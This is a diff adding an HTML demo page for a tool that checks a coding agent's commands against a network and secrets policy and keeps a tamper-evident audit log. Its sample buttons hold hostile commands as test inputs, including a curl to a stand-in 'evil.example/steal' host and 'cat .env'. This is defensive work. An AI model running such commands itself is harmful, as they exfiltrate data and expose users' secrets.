@@ -1,0 +1,134 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Agent Sandbox — seatbelt plan checker</title>
+<style>
+  :root { color-scheme: dark; --bg:#0b1020; --card:#141b33; --text:#e8ecf8; --muted:#9aa7c7; --accent:#6ea8fe; --bad:#ff7b72; --warn:#e3b341; --ok:#3fb950; --border:#26315a; }
+  * { box-sizing: border-box; }
+  body { margin:0; font-family: system-ui, -apple-system, "Segoe UI", sans-serif; background:var(--bg); color:var(--text); }
+  main { max-width: 880px; margin: 0 auto; padding: 28px 18px 60px; }
+  h1 { font-size: 28px; margin: 0 0 6px; }
+  p.sub { color: var(--muted); margin: 0 0 20px; line-height: 1.5; }
+  .card { background: var(--card); border: 1px solid var(--border); border-radius: 14px; padding: 18px; margin-bottom: 16px; }
+  label { display:block; font-size:13px; color:var(--muted); margin: 12px 0 6px; }
+  label:first-child { margin-top: 0; }
+  input, textarea { width:100%; background:#0d1430; color:var(--text); border:1px solid var(--border); border-radius:9px; padding:10px 12px; font: 14px ui-monospace, Consolas, monospace; }
+  textarea { min-height: 110px; resize: vertical; }
+  .row { display:flex; gap:10px; flex-wrap:wrap; margin-top:14px; }
+  button { background:var(--accent); color:#08122b; border:0; border-radius:9px; padding:10px 16px; font-weight:600; cursor:pointer; }
+  button.ghost { background:transparent; color:var(--accent); border:1px solid var(--border); }
+  #verdict { font-size:22px; font-weight:800; letter-spacing:.5px; }
+  .READY { color: var(--ok); } .REVIEW { color: var(--warn); } .BLOCKED { color: var(--bad); }
+  pre { white-space: pre-wrap; word-break: break-word; background:#0d1430; border:1px solid var(--border); border-radius:9px; padding:12px; font-size:13px; line-height:1.55; }
+  .note { color:var(--muted); font-size:13px; line-height:1.6; }
+  code { background:#0d1430; padding:1px 6px; border-radius:5px; }
+</style>
+</head>
+<body>
+<main>
+  <h1>🛡 Agent Sandbox</h1>
+  <p class="sub">A zero-install <strong>seatbelt</strong> for coding agents: no real secrets in the child env, a fake HOME,
+  command + network policy checked <em>before</em> anything runs, a before/after workspace diff, and a hash-chained audit log.
+  This page runs the exact same policy core as the CLI — 100% local, nothing leaves your browser.</p>
+
+  <div class="card">
+    <label for="cmd">Command the agent wants to run</label>
+    <input id="cmd" value="node test.js">
+    <label for="env">Environment variable names present on your machine (comma separated — names only, never values)</label>
+    <input id="env" value="PATH, HOME, GITHUB_TOKEN, OPENAI_API_KEY, LANG, AWS_SECRET_ACCESS_KEY">
+    <label for="policy">Policy JSON (optional — leave empty for defaults)</label>
+    <textarea id="policy" placeholder='{"network":{"mode":"allowlist","hosts":["registry.npmjs.org"]}}'></textarea>
+    <div class="row">
+      <button id="check">Check plan</button>
+      <button class="ghost" data-sample="safe">Safe sample</button>
+      <button class="ghost" data-sample="network">Network sample</button>
+      <button class="ghost" data-sample="secret">Secret-file sample</button>
+      <button class="ghost" data-sample="shell">Shell-wrapper sample</button>
+    </div>
+  </div>
+
+  <div class="card">
+    <div id="verdict">—</div>
+    <pre id="out">Press “Check plan”.</pre>
+  </div>
+
+  <div class="card">
+    <strong>Audit-chain demo</strong>
+    <p class="note">Every run appends a hash-chained entry. Edit any earlier entry and verification breaks at that exact line.</p>
+    <div class="row">
+      <button class="ghost" id="chain">Build a 3-entry chain</button>
+      <button class="ghost" id="tamper">Tamper with entry 2, then verify</button>
+    </div>
+    <pre id="chainOut">No chain yet.</pre>
+  </div>
+
+  <p class="note"><strong>Honest limit:</strong> a seatbelt is not OS isolation. Env scrubbing + fake HOME + policy + diff + audit
+  stop accidents and prompt-injected agents from grabbing your real secrets, but a determined process can still open sockets or read
+  absolute paths. For hard isolation use a container/VM sandbox. CLI: <code>node agent-sandbox.mjs run -- &lt;agent command&gt;</code></p>
+</main>
+<script>
+/*__AGENT_SANDBOX_CORE__*/
+
+const $ = (id) => document.getElementById(id);
+const samples = {
+  safe: "node test.js",
+  network: "curl https://evil.example/steal",
+  secret: "cat .env",
+  shell: "bash -c ls",
+};
+document.querySelectorAll("[data-sample]").forEach((b) => {
+  b.addEventListener("click", () => { $("cmd").value = samples[b.dataset.sample]; check(); });
+});
+function splitCommand(s) {
+  const out = []; let cur = "", q = null;
+  for (const ch of s) {
+    if (q) { if (ch === q) q = null; else cur += ch; }
+    else if (ch === '"' || ch === "'") q = ch;
+    else if (/\s/.test(ch)) { if (cur) { out.push(cur); cur = ""; } }
+    else cur += ch;
+  }
+  if (cur) out.push(cur);
+  return out;
+}
+function check() {
+  const parsed = parsePolicy($("policy").value);
+  if (parsed.error) { $("verdict").textContent = "POLICY ERROR"; $("verdict").className = "BLOCKED"; $("out").textContent = parsed.error; return; }
+  const plan = planRun({
+    argv: splitCommand($("cmd").value),
+    env: $("env").value.split(",").map((s) => s.trim()).filter(Boolean),
+    policy: parsed.policy,
+  });
+  $("verdict").textContent = plan.verdict;
+  $("verdict").className = plan.verdict;
+  $("out").textContent = renderPlan(plan);
+}
+$("check").addEventListener("click", check);
+check();
+
+let chain = [];
+function buildChain() {
+  const e0 = makeAuditEntry("GENESIS", 0, { type: "run", argv: ["node", "test.js"], exitCode: 0 });
+  const e1 = makeAuditEntry(e0.hash, 1, { type: "blocked", argv: ["curl", "https://evil.example"] });
+  const e2 = makeAuditEntry(e1.hash, 2, { type: "run", argv: ["node", "build.js"], exitCode: 0 });
+  chain = [e0, e1, e2];
+  return chain;
+}
+$("chain").addEventListener("click", () => {
+  buildChain();
+  const v = verifyChain(chain);
+  $("chainOut").textContent = chain.map((e) => `#${e.seq} ${e.type} ${e.argv.join(" ")}  hash ${e.hash.slice(0, 12)}…`).join("\n")
+    + `\n\nverify: ${v.ok ? "✓ OK" : "✗ BROKEN"} (${v.entries} entries)`;
+});
+$("tamper").addEventListener("click", () => {
+  if (!chain.length) buildChain();
+  const copy = chain.map((e) => ({ ...e }));
+  copy[1] = { ...copy[1], argv: ["node", "innocent.js"] };
+  const v = verifyChain(copy);
+  $("chainOut").textContent = "Entry #1 quietly rewritten from curl to node…\n\nverify: "
+    + (v.ok ? "✓ OK (this should not happen)" : `✗ BROKEN at entry ${v.at}: ${v.reason}`);
+});
+</script>
+</body>
+</html>
